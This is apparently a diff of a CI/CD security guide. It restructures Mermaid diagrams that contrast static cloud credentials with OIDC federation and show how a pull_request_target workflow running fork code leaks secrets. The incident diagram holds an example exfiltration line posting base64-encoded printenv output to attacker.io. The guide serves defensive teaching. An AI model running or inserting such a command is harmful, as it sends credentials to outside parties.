@@ -17,54 +17,59 @@ A CI/CD pipeline possesses elevated administrative privileges: it compiles arbit
 
 ### Static Secrets vs OpenID Connect (OIDC) Federation
 
+**Part 1: Path A — Flawed Legacy Architecture (Static Credentials)**
+
 ```mermaid
 sequenceDiagram
     autonumber
-    rect rgb(255, 235, 235)
-        Note over Runner1,Cloud1: Path A: Flawed Legacy Architecture (Static Credentials)
-        actor Runner1 as GitHub Actions Runner
-        participant Cloud1 as Cloud Provider IAM (AWS/Azure/GCP)
-        Runner1->>Cloud1: Authenticates using static secret (Stored in GitHub Secrets for 2 years!)
-        Note over Runner1,Cloud1: ⚠️ Credential is permanent, un-scoped, and valid from any IP on earth!<br/>If leaked into build logs or third-party action, attacker maintains indefinite access!
-    end
+    actor Runner1 as Actions Runner
+    participant Cloud1 as Cloud IAM (AWS/Azure/GCP)
 
-    rect rgb(235, 255, 235)
-        Note over Runner2,Cloud2: Path B: Modern Zero-Trust Architecture (OIDC Federation)
-        actor Runner2 as GitHub Actions Runner
-        participant GHOIDC as GitHub OIDC Issuer (token.actions.githubusercontent.com)
-        participant Cloud2 as Cloud Provider STS (AWS STS / Azure Entra / GCP WIF)
-        Runner2->>GHOIDC: Request short-lived OIDC JWT (permissions: id-token: write)
-        GHOIDC-->>Runner2: Signed JWT with claims: [repo, branch, environment]
-        Runner2->>Cloud2: Present JWT to Cloud STS
-        Note over Cloud2: Cryptographically verifies signature & validates claim:<br/>sub: repo:my-org/api:environment:production
-        Cloud2-->>Runner2: Mint ephemeral 15-minute temporary session token
-        Note over Runner2: Zero secrets stored in GitHub! Token auto-expires after 15 minutes!
-    end
+    Runner1->>Cloud1: Auth with static secret (2-year-old GitHub Secret)
+    Note over Runner1,Cloud1: Permanent, un-scoped, valid from any IP<br/>If leaked in logs, attacker keeps indefinite access
+```
+
+**Part 2: Path B — Modern Zero-Trust Architecture (OIDC Federation)**
+
+```mermaid
+sequenceDiagram
+    autonumber
+    actor Runner2 as Actions Runner
+    participant GHOIDC as GitHub OIDC Issuer
+    participant Cloud2 as Cloud STS / WIF
+
+    Runner2->>GHOIDC: Request OIDC JWT (id-token: write)
+    GHOIDC-->>Runner2: Signed JWT [repo, branch, env]
+    Runner2->>Cloud2: Present JWT to Cloud STS
+    Note over Cloud2: Verifies signature & sub claim:<br/>repo:my-org/api:environment:production
+    Cloud2-->>Runner2: Mint 15-min ephemeral session token
+    Note over Runner2: Zero secrets stored - expires in 15m
 ```
 
 ---
 
 ### The Pull Request Security Boundary: `pull_request` vs `pull_request_target`
 
+**Part 1: `on: pull_request` (Safe Default)**
+
 ```mermaid
 flowchart TD
-    subgraph EventPR ["on: pull_request (Safe Default)"]
-        PRRun["Runs in context of FORK / PR Branch"]
-        PRSec["Secrets: ❌ WITHHELD by default"]
-        PRPerm["GITHUB_TOKEN: Read-Only"]
-        PRRun --- PRSec
-        PRRun --- PRPerm
-    end
+    PRRun["Runs in context of FORK / PR Branch"]
+    PRSec["Secrets: WITHHELD by default"]
+    PRPerm["GITHUB_TOKEN: Read-Only"]
+    PRRun --- PRSec
+    PRRun --- PRPerm
+```
 
-    subgraph EventPRT ["on: pull_request_target (High Risk!)"]
-        PRTRun["Runs in context of BASE REPO (main)"]
-        PRTSec["Secrets: ✅ ACCESSIBLE!"]
-        PRTPerm["GITHUB_TOKEN: Read/Write Access"]
-        PRTRun --- PRTSec
-        PRTRun --- PRTPerm
-        Exploit["🚨 CRITICAL EXPLOIT:<br/>If you run 'actions/checkout' with 'ref: ${{ github.event.pull_request.head.sha }}'<br/>and execute an npm/make build script, the attacker's PR code can STEAL all repository secrets!"]
-        PRTRun --- Exploit
-    end
+**Part 2: `on: pull_request_target` (High Risk!)**
+
+```mermaid
+flowchart TD
+    PRTRun["Runs in context of BASE REPO (main)"]
+    PRTSec["Secrets: ACCESSIBLE"]
+    PRTPerm["GITHUB_TOKEN: Read/Write"]
+    Exploit["CRITICAL EXPLOIT: Checkout of PR head.sha<br/>+ npm/make script STEALS all repo secrets"]
+    PRTRun --- PRTSec --- PRTPerm --- Exploit
 ```
 
 ---
@@ -131,24 +136,34 @@ An anonymous external contributor submitted a pull request that subtly modified 
 
 ### The Catastrophic Failure Sequence
 
+**Part 1: Privileged Checkout of Untrusted Fork Code**
+
 ```mermaid
 sequenceDiagram
     autonumber
-    actor Attacker as Malicious Fork Contributor
-    participant GH as GitHub Actions Engine
-    participant Runner as Runner VM (Base Repo Context)
-    participant HackerServer as Attacker C2 Server
-    actor Maintainer as Repository Maintainer
+    actor Attacker as Fork Contributor
+    participant GH as GitHub Actions
+    participant Runner as Runner (Base Context)
 
-    Attacker->>GH: Open Fork PR: Subtly alters test script to curl process.env
-    Note over GH: Workflow triggers via: on: pull_request_target!<br/>Has full access to production secrets!
-    GH->>Runner: Provision Runner with base repository write secrets
-    Runner->>Runner: actions/checkout ref: ${{ github.event.pull_request.head.sha }}
-    Note over Runner: Checks out untrusted attacker code into privileged context!
-    Runner->>Runner: Runs: npm run test / benchmark
-    Runner->>HackerServer: HTTP POST https://attacker.io/leak $(printenv | base64)
-    HackerServer-->>Attacker: Captures AWS_SECRET_ACCESS_KEY and DOCKER_TOKEN!
-    Attacker->>Maintainer: Extortion / Cryptomining attack initiated across AWS account!
+    Attacker->>GH: Open Fork PR altering test script to curl env
+    Note over GH: Triggers on: pull_request_target<br/>Unlocks base repo write secrets
+    GH->>Runner: Provision Runner with base secrets
+    Note over Runner: actions/checkout ref: head.sha<br/>Checks out untrusted code into privileged VM
+```
+
+**Part 2: Secret Exfiltration & Account Compromise**
+
+```mermaid
+sequenceDiagram
+    autonumber
+    participant Runner as Runner (Base Context)
+    participant HackerServer as Attacker C2 Server
+    actor Attacker as Fork Contributor
+
+    Note over Runner: Runs npm run test / benchmark
+    Runner->>HackerServer: POST https://attacker.io/leak $(printenv | base64)
+    HackerServer-->>Attacker: Captures AWS & Docker Hub tokens
+    Note over Attacker: Initiates extortion / cryptomining
 ```
 
 ### Root Cause Analysis
